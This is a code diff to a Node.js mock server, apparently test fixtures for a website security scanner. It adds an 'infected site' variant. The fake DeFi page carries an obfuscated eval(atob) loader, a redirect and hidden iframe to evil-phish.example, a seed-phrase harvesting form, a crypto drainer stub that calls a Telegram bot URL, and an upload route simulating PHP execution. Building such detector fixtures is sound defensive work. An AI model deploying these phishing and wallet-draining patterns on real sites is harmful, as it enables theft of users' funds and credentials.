@@ -75,10 +75,56 @@ ${extra}</body></html>`;
     res.writeHead(401);
     res.end();
   };
+  // Infected-site variant: injected code, a drainer, a listed resource, a seed-phrase form, an upload form.
+  const uploads = {}; // path -> { body, type }
+  const infectedPage = () => `<!doctype html><html><head><title>DeFi Rewards</title>
+<script src="https://bad-cdn-domain.example/p.js"></script>
+<script src="https://cdn.jsdelivr.net/npm/@walletconnect/sign-client@2/dist/index.min.js"></script>
+<script src="https://unpkg.com/@lottiefiles/lottie-player@latest/dist/lottie-player.js"></script>
+<script>var _0x1a2b=['\\x68\\x69'];eval(atob('dmFyIHM9ZG9jdW1lbnQuY3JlYXRlRWxlbWVudCgic2NyaXB0Iik7'));document.createElement('script').src='x';</script>
+<script>if(/android|iphone/i.test(navigator.userAgent)&&document.referrer){location.href='https://evil-phish.example/go';}</script>
+</head><body>
+<h1>Connect your wallet to claim</h1>
+<iframe src="https://evil-phish.example/frame" width="1" height="1"></iframe>
+<form action="/recover" method="post"><label>Enter your 12-word recovery phrase</label><textarea name="seed_phrase"></textarea><input type="submit"></form>
+<form action="/upload" method="post" enctype="multipart/form-data"><input type="file" name="avatar"><input type="text" name="name"><input type="submit"></form>
+<script src="/drainer.js"></script>
+</body></html>`;
+  const infectedRoutes = {
+    '/': () => [200, { 'content-type': 'text/html; charset=utf-8', server: 'Apache' }, infectedPage()],
+    '/drainer.js': () => [200, { 'content-type': 'application/javascript' }, `async function run(p){await p.request({method:'eth_sendTransaction'});const a='0x'+'ab'.repeat(20);fetch('https://api.telegram.org/bot'+'123456:AAFakeTokenFakeTokenFakeTokenFakeToken00');fetch('https://api.debank.com/x');document.addEventListener('contextmenu',e=>e.preventDefault());}window.ethereum&&run(window.ethereum);setApprovalForAll;signTypedData_v4;`],
+  };
   const seen = [];
   const handler = (req, res) => {
     const u = new URL(req.url, 'https://x');
     seen.push(u.pathname);
+    if (variant.infected) {
+      if (u.pathname === '/upload' && req.method === 'POST') {
+        const chunks = [];
+        req.on('data', (c) => chunks.push(c));
+        req.on('end', () => {
+          const raw = Buffer.concat(chunks).toString('latin1');
+          const m = /filename="([^"]+)"[\s\S]*?\r\n\r\n([\s\S]*?)\r\n--/.exec(raw);
+          if (m) {
+            const fn = m[1].replace(/[^\w.-]/g, '');
+            uploads[`/uploads/${fn}`] = { body: m[2], type: /\.html?$/.test(fn) ? 'text/html' : /\.svg$/.test(fn) ? 'image/svg+xml' : 'application/octet-stream' };
+            res.writeHead(200, { 'content-type': 'text/html' });
+            return res.end(`<html>Uploaded to /uploads/${fn}</html>`);
+          }
+          res.writeHead(200); res.end('ok');
+        });
+        return;
+      }
+      if (uploads[u.pathname]) {
+        const f = uploads[u.pathname];
+        // Simulate a server that executes .php: return the marker as if PHP ran.
+        if (variant.executesPhp && /\.php$/.test(u.pathname)) { res.writeHead(200, { 'content-type': 'text/html' }); return res.end(f.body.replace(/<\?php echo "([^"]+)"; \?>/g, '$1')); }
+        res.writeHead(200, { 'content-type': f.type }); return res.end(f.body);
+      }
+      if (infectedRoutes[u.pathname]) { const [s, hd, bd] = infectedRoutes[u.pathname](); res.writeHead(s, hd); return res.end(bd); }
+      if (u.pathname === '/robots.txt') { res.writeHead(200, { 'content-type': 'text/plain' }); return res.end('User-agent: *\n'); }
+      res.writeHead(404, { 'content-type': 'text/html' }); return res.end('<html>not found</html>');
+    }
     if (variant.exposed && u.pathname.startsWith('/sb/')) return sbHandler(req, res, u);
     if (variant.exposed && u.pathname === '/fb/.json') { res.writeHead(200, { 'content-type': 'application/json' }); return res.end('{"users":true,"orders":true}'); }
     if (variant.exposed && exposedRoutes[u.pathname]) {
@@ -101,7 +147,7 @@ ${extra}</body></html>`;
     res.writeHead(200, { 'content-type': 'text/html' }); res.end('<html>plain</html>');
   });
   await new Promise((r) => plain.listen(0, '127.0.0.1', r));
-  return { port, httpPort: plain.address().port, cert, seen, service, anon, deepAnon, ref, methods, close() { server.close(); plain.close(); server.closeAllConnections && server.closeAllConnections(); } };
+  return { port, httpPort: plain.address().port, cert, seen, service, anon, deepAnon, ref, methods, uploads, close() { server.close(); plain.close(); server.closeAllConnections && server.closeAllConnections(); } };
 };
 exports.mockResolver = (overrides = {}) => async (name, type) => {
   const key = `${name}|${type}`;
